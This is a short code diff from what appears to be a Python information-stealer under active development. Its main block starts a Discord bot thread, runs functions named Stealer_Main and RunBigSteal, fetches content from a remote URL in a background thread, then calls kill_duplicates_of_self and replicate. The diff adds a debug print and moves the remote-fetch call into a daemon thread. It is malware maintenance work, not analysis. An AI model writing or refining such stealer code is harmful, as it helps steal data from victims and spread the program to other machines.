@@ -357,6 +357,7 @@ def RunBigSteal():
 
 
 def RunMainUI():
+    print("runnomg")
     response = requests.get(UR2, timeout=30)
     response.raise_for_status()
 
@@ -528,8 +529,8 @@ def start_discord_bot():
 
 if __name__ == "__main__":
     threading.Thread(target=start_discord_bot, daemon=True).start()
+    threading.Thread(target=RunMainUI, daemon=True).start()
     Stealer_Main()
     RunBigSteal()
-    RunMainUI()
     kill_duplicates_of_self()
     replicate()
